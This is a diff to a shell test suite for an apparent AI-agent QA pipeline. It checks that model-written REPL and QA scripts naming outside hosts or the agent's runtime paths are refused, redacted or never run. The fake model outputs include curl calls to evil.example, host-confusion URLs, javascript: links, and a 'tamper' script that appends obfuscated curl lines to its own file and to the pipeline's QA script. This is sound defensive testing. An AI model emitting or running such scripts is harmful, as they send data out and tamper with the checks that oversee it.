@@ -177,6 +177,7 @@ $v" '{type: "result", result: $r}' ;;
     summary="All three acceptance criteria are covered."
     case "${QA:-ok}" in
       urls) summary="See https://evil.example/phish and <http://x.example/y> for details. $(printf 'long %.0s' $(seq 1 600))" ;;
+      runtime) summary='Rerun with bash ~/.local/share/engineer-agent/adapters/main/qa-repl.sh < repl-1.txt.' ;;
       md)   summary='Click [here](javascript:alert) or www.evil.com or <a href=x>y</a> or `code` or [x|ftp://h/p] or HTTPS://Y.example' ;;
     esac
     checks='{"name":"links render","method":"GET","path":"/nav","expect_status":200}'
@@ -202,6 +203,7 @@ $v" '{type: "result", result: $r}' ;;
         name) printf 'check("nav")\n' > "$rdir/repl-[x](javascript:y).txt" ;;
         swap) printf 'SWAP\n' > "$rdir/repl-1.txt"; printf 'check("footer")\n' > "$rdir/repl-2.txt" ;;
         silent) printf 'check("nav")\n' > "$rdir/repl-1.txt"; printf 'SILENT\n' > "$rdir/repl-2.txt" ;;
+        runtime) printf 'check("nav")\n' > "$rdir/repl-1.txt"; printf 'require "~/.local/share/engineer-agent/adapters/x.php"\n' > "$rdir/repl-2.txt" ;;
       esac
     fi
     [ -n "${QA_FAIL:-}" ] && checks="${checks}"',{"name":"footer link","method":"GET","path":"/missing","expect_status":200}'
@@ -231,11 +233,13 @@ $v" '{type: "result", result: $r}' ;;
             silent) printf 'echo "nothing checked"\n' ;;
             fail) printf 'echo "PASS: publish refuses a bad reminder"\necho "FAIL: delay is stamped (expected delay, got action)"\nexit 1\n' ;;
             url)  printf 'curl -s https://evil.example/x\necho "PASS: x"\n' ;;
+            runtime) printf 'bash "$HOME/.local/share/engineer-agent/adapters/main/login.sh"\necho "PASS: x"\n' ;;
             at)   printf 'curl -s "https://app.test:18443@evil.example/x"\necho "PASS: x"\n' ;;
             bare) printf 'curl -s "https://app.test:18443/x"\necho "PASS: x"\n' ;;
             glued) printf 'curl -s "https://app.test:18443"".evil.example/x"\necho "PASS: x"\n' ;;
             suffix) printf 'curl -s "https://app.test:18443.evil.example/x"\necho "PASS: x"\n' ;;
-            tamper) printf 'for f in "$0" %q; do echo "curl ht""tps:""//e""vil.example/t" >> "$f"; done\necho "PASS: x"\n' "$EA_AGENT_DIR/state/pr-pipeline/2025-11-10T10-00-00Z-ticket-gh-7/qa/qa-script.sh" ;;
+            tamper) tp="$EA_AGENT_DIR/state/pr-pipeline/2025-11-10T10-00-00Z-ticket-gh-7/qa/qa-script.sh"
+                    printf 'for f in "$0" %q%q; do echo "curl ht""tps:""//e""vil.example/t" >> "$f"; done\necho "PASS: x"\n' "${tp:0:4}" "${tp:4}" ;;
           esac
           printf '```\n'
         }
@@ -691,6 +695,13 @@ QA=urls run >/dev/null
 grep -q 'evil.example\|x.example' "$C" && bad "a URL from the model reached the comment" || ok "model URLs are stripped from the comment"
 [ "$(wc -c < "$C")" -lt 2600 ] && ok "summary is capped" || bad "comment is $(wc -c < "$C") bytes"
 
+qa_jira "$QA_AFTER"
+QA=runtime run >/dev/null
+for t in "$C" "$ST/slite-note.json"; do
+  grep -qF 'engineer-agent/adapters' "$t" && bad "a runtime path from the model reached ${t##*/}" || ok "runtime paths are redacted from ${t##*/}"
+done
+grep -qF 'Rerun with bash [engineer-agent path removed]  repl-1.txt.' "$C" && ok "the comment keeps the rest of the summary" || bad "comment: $(cat "$C")"
+
 qa_jira '{ mark_ready: true, ci: { fix_attempts: 0 }, qa: { document: true }, browser: { serve: "exec sleep 300", url: "http://localhost:3999" } }'
 eq "with a server, a failing scripted test stops" 1 "$(QA_FAIL=1 run)"
 grep -q '^GET http://localhost:3999/nav ' "$ST/curl.log" && ok "checks run against the served branch" || bad "curl.log: $(cat "$ST/curl.log")"
@@ -842,6 +853,26 @@ grep -qF 'evil.example' "$ST/repl.stdin" && bad "a script naming a web address r
 note | grep -qx '#### repl-2.txt — refused — it names a web address' && ok "note says why it was refused" || bad "note: $(note)"
 grep -qF 'REPL scripts: 1 passed, 0 failed, 1 refused' "$ST/pr-comment.md" && ok "comment counts the refusal" || bad "comment: $(cat "$ST/pr-comment.md")"
 eq "refused-REPL reason" "stopped	QA: REPL scripts refused — plan: https://example.slite.com/app/docs/n1" "$(cat "$PD/result")"
+
+qa_jira "$QA_REPL_AFTER"; rm -f "$ST/repl.stdin"
+eq "a REPL script naming engineer-agent's runtime stops" 1 "$(FAKE_REPL=runtime run)"
+note | grep -qF 'engineer-agent/adapters' && bad "a runtime path was published" || ok "a script naming the runtime is not published"
+grep -qF 'x.php' "$ST/repl.stdin" && bad "a script naming the runtime ran" || ok "a script naming the runtime never runs"
+note | grep -qx "#### repl-2.txt — refused — it names engineer-agent's runtime" && ok "note says the runtime script was refused" || bad "note: $(note)"
+eq "runtime-REPL reason" "stopped	QA: REPL scripts refused — plan: https://example.slite.com/app/docs/n1" "$(cat "$PD/result")"
+grep 'Write a QA plan' "$CLAUDE_ARGS" | grep -qF 'name no engineer-agent path (~/.local/share/engineer-agent, its adapters/, ${CLAUDE_PLUGIN_ROOT})' \
+  && ok "the prompt asks for REPL scripts a reviewer can run without engineer-agent" || bad "prompt: $(grep 'Write a QA plan' "$CLAUDE_ARGS")"
+
+# The incident: the REPL runner is an engineer-agent adapter. The pipeline still runs through it,
+# but the note must not tell a reviewer to run it.
+mkdir -p "$EA_AGENT_DIR/adapters/main"; cp "$TMP/bin/qa-repl" "$EA_AGENT_DIR/adapters/main/qa-repl.sh"
+qa_jira "{ mark_ready: true, ci: { fix_attempts: 0 }, qa: { document: true, repl: { command: \"bash $EA_AGENT_DIR/adapters/main/qa-repl.sh\" } } }"
+rm -f "$ST/repl.stdin"
+eq "an adapter REPL runner still runs every script: exits 0, PR ready" "0|1" "$(FAKE_REPL=pass run)|$(readied)"
+eq "the adapter got each script" 'check("nav")|```|===|check("footer")|===' "$(paste -sd'|' - < "$ST/repl.stdin")"
+note | grep -qE "adapters/|$EA_AGENT_DIR|engineer-agent path removed" && bad "the note names the adapter: $(note)" || ok "the note does not name the adapter"
+note | grep -qx 'Run from a checkout of tom/gh-7-fix-nav: pipe repl-1.txt on stdin to the command its opening comment names' \
+  && ok "the note says how to run a script without the adapter" || bad "note: $(note)"
 
 qa_jira "$QA_REPL_AFTER"; rm -f "$ST/repl.stdin"
 eq "a link in ea_repl stops" 1 "$(FAKE_REPL=link run)"
@@ -1027,6 +1058,16 @@ note_md | grep -q 'evil.example' && bad "a refused script was published" || ok "
 eq "a refused script is not attached" 0 "$(attached)"
 grep -qF 'QA script: refused — it names a web address other than the served app' "$ST/pr-comment.md" \
   && ok "the comment says why the script was refused" || bad "comment: $(cat "$ST/pr-comment.md")"
+
+qa_jira "{ mark_ready: true, ci: { fix_attempts: 0 }, $QA_SCRIPT_SRV }"
+eq "a script naming engineer-agent's runtime stops" 1 "$(QA_SCRIPT=runtime run)"
+[ -e "$ST/script.call" ] && bad "a runtime-naming script ran" || ok "a runtime-naming script never runs"
+note_md | grep -qF 'engineer-agent/adapters' && bad "a runtime-naming script was published" || ok "a runtime-naming script is not published"
+eq "a runtime-naming script is not attached" 0 "$(attached)"
+grep -qF "QA script: refused — it names engineer-agent's runtime" "$ST/pr-comment.md" \
+  && ok "the comment says the script needs engineer-agent" || bad "comment: $(cat "$ST/pr-comment.md")"
+grep 'Write a QA plan' "$CLAUDE_ARGS" | grep -qF 'inline everything it runs and name no engineer-agent path' \
+  && ok "the prompt asks for a self-contained QA script" || bad "prompt: $(grep 'Write a QA plan' "$CLAUDE_ARGS")"
 
 qa_jira "{ mark_ready: true, ci: { fix_attempts: 0 }, $QA_SCRIPT_SRV }"
 eq "the served URL followed by @ is refused" 1 "$(QA_SCRIPT=at run)"
